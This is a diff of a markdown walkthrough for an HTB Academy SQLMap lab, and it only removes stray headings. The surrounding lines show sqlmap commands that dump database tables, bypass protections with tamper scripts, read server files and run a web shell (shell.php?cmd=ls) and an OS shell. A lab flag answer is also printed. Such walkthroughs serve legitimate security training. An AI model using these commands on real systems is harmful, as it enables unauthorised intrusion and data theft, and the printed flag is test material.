@@ -70,9 +70,6 @@ Method: first lets go to the browser to the website itself:
 `http://<target-IP>:<target-port>/`
 
 
-
-### We select 'Case #2'
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -118,9 +115,6 @@ Parameter 'id' is vulnerable.. we can stop testing.. and get to the results…
 *_Figure 3.4 — Lab execution and output verification (Page 3)_*
 
 
-
-### When selecting 'click here' – we get to 'id=1' value
-
 > **Lab Question (Page 4)**: What's the contents of table flag3? (Case #3)
 >
 > **Flag / Answer**: `HTB{c00k13_m0n573r_15_7h1nk1n6_0f_6r475}`
@@ -148,9 +142,6 @@ cookie="id=1" --dbs --dump --batch --level=5 --risk=3
 *_Figure 4.3 — Lab execution and output verification (Page 4)_*
 
 
-
-### here.. however at the end of which….
-
 we will get familiar output format to the case #2, which will not be repeated
 here.. however at the end of which….:
 
@@ -162,9 +153,6 @@ Here are explanation on the flags:
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/sqlmap-essentials/p005_02.png)
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
 
-
-
-### and same as previous injections
 
 > **Lab Question (Page 6)**: What's the contents of table flag4? (Case #4)
 >
@@ -191,7 +179,6 @@ and same as previous injections:
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
 
 
-
 ### Attack Tuning
 
 > **Lab Question (Page 7)**: What's the contents of table flag5? (Case #5)
@@ -205,7 +192,6 @@ and same as previous injections:
 sqlmap -u "http://<target-ip>:<target-port>/case5.php?id=1"
 --dbs --dump --batch --level=5 --risk=3 -T flag5 --no-cast
 ```
-
 
 
 *
@@ -274,7 +260,6 @@ level=5 --risk=3
 *_Figure 10.1 — Lab execution and output verification (Page 10)_*
 
 
-
 ### Database Enumeration
 
 > **Lab Question (Page 11)**: What's the contents of table flag1 in the testdb database? (Case #1)
@@ -311,7 +296,6 @@ risk=3
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
 ### Advanced Database Enumeration
 
 > **Lab Question (Page 13)**: What's the name of the column containing "style" in it's name? (Case #1)
@@ -345,9 +329,6 @@ We will also assume that the database is named 'testdb', and table is named
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/sqlmap-essentials/p013_02.jpg)
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
 
-
-
-### Lets find the columns list for good order
 
 Lets find the columns list for good order:
 ```bash
@@ -386,7 +367,6 @@ sqlmap -u "http://<target-IP>:<target-port>/case1.php?id=1"
 *_Figure 15.2 — Lab execution and output verification (Page 15)_*
 
 
-
 ### Bypassing Web Application Protections
 
 > **Lab Question (Page 16)**: What's the contents of table flag8? (Case #8)
@@ -409,9 +389,6 @@ Now, we turn the interceptor on, and enter 'submit':
 *_Figure 16.2 — Lab execution and output verification (Page 16)_*
 
 
-
-### Now we can insert that to our sqlmap command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -431,9 +408,6 @@ but of course it may change for every request. *:
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sqlmap-essentials/p017_02.jpg)
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
-
-
-### There is a 'click here' button, lets click it
 
 > **Lab Question (Page 18)**: What's the contents of table flag9? (Case #9)
 >
@@ -485,9 +459,6 @@ data='id=1' --method POST --batch --dump -T flag10 --no-cast
 *_Figure 19.3 — Lab execution and output verification (Page 19)_*
 
 
-
-### we will get this error
-
 *
 *
 we will get this error:
@@ -519,9 +490,6 @@ data='id=1' --method POST --batch --dump -T flag10 --no-cast -
 ![Figure 20.4 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sqlmap-essentials/p020_04.jpg)
 *_Figure 20.4 — Lab execution and output verification (Page 20)_*
 
-
-
-### We will use the tamperscript 'between'
 
 > **Lab Question (Page 21)**: What's the contents of table flag11? (Case #11)
 >
@@ -563,7 +531,6 @@ flag11 --no-cast
 *_Figure 22.2 — Lab execution and output verification (Page 22)_*
 
 
-
 ### OS Exploitation
 
 > **Lab Question (Page 23)**: Try to use SQLMap to read the file "/var/www/html/flag.txt".
@@ -597,9 +564,6 @@ sqlmap -u "http://<target-IP>:<target-port>/?id=1" --is-dba
 *_Figure 23.3 — Lab execution and output verification (Page 23)_*
 
 
-
-### proceed
-
 Value 'True' means we do have DBA privileges, which is great! We may
 proceed:
 ```bash
@@ -624,9 +588,6 @@ cat /home/<attacking-box-user>/.local/share/sqlmap/output/<target-IP>/files/_var
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/sqlmap-essentials/p024_03.jpg)
 *_Figure 24.3 — Lab execution and output verification (Page 24)_*
 
-
-
-### via SQL
 
 > **Lab Question (Page 25)**: Use SQLMap to get an interactive OS shell on the remote host and try to find another flag within the host.
 >
@@ -663,9 +624,6 @@ curl http://<target-IP>:<target-port>/shell.php?cmd=ls
 *_Figure 25.2 — Lab execution and output verification (Page 25)_*
 
 
-
-### machine, after shell.php is injected to it
-
 It works (and that flag is the already obtained flag, ignore that).
 
 Now sqlmap provides us with build in way to obtain a shell to the target
@@ -693,9 +651,6 @@ find / -type f -name flag.txt | grep flag.txt
 *_Figure 26.3 — Lab execution and output verification (Page 26)_*
 
 
-
-### The second flag is in the base '/' path, lets get it
-
 The second flag is in the base '/' path, lets get it:
 ```bash
 cat /flag.txt
@@ -706,7 +661,6 @@ cat /flag.txt
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/sqlmap-essentials/p027_02.jpg)
 *_Figure 27.2 — Lab execution and output verification (Page 27)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -758,9 +712,6 @@ Lets right-click the request, and save the item to a file 'request.txt':
 *_Figure 29.3 — Lab execution and output verification (Page 29)_*
 
 
-
-### 'request.txt' file
-
 →
 
 Now, there was some trial and error with the command parameters, especially
@@ -783,9 +734,6 @@ the command will base its attack based on the request stored in the
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/sqlmap-essentials/p030_03.jpg)
 *_Figure 30.3 — Lab execution and output verification (Page 30)_*
 
-
-
-### in 'production' database
 
 *
 *
